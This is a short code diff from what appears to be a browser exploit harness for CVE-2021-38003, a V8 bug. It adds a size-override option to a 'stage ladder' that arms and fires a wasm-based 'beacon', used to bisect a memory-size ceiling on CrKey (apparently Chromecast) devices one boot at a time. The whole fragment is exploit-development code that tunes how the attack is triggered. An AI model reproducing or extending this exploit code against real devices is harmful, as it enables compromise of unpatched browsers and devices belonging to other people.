@@ -771,9 +771,29 @@
         // The CVE-2021-38003 beacon: invoke the wasm export (trampoline -> beacon).
         // If the beacon is not yet armed (stageW unverified), run the stage ladder
         // first, then fire.
-        if (!BEACON.STAGEW_VERIFIED) {
-          report('beacon:arming', { t: Date.now() });
-          try { beaconMain(); } catch (e) { beaconReport('beacon:error', false, String(e)); }
+        // Optional payload.size (hex or dec int) restricts the ladder to one
+        // size — used to bisect the CrKey ceiling with one size per fresh boot.
+        var sizeOverride = null;
+        if (payload && payload.size != null) {
+          var sv = payload.size;
+          if (typeof sv === 'string' && sv.charAt(0) === '0' && sv.charAt(1) === 'x') {
+            sv = parseInt(sv, 16);
+          } else if (typeof sv === 'string') {
+            sv = parseInt(sv, 10);
+          }
+          if (typeof sv === 'number' && sv > 0) { sizeOverride = sv; }
+        }
+        var savedLadder = SIZE_LADDER.slice();
+        if (sizeOverride) { SIZE_LADDER.length = 0; SIZE_LADDER.push(sizeOverride); }
+        try {
+          if (!BEACON.STAGEW_VERIFIED) {
+            report('beacon:arming', { t: Date.now(), size: sizeOverride || null });
+            try { beaconMain(); } catch (e) { beaconReport('beacon:error', false, String(e)); }
+          }
+        } finally {
+          // Restore the full ladder for the next fire.
+          SIZE_LADDER.length = 0;
+          for (var si = 0; si < savedLadder.length; si++) SIZE_LADDER.push(savedLadder[si]);
         }
         fireBeacon();
       },
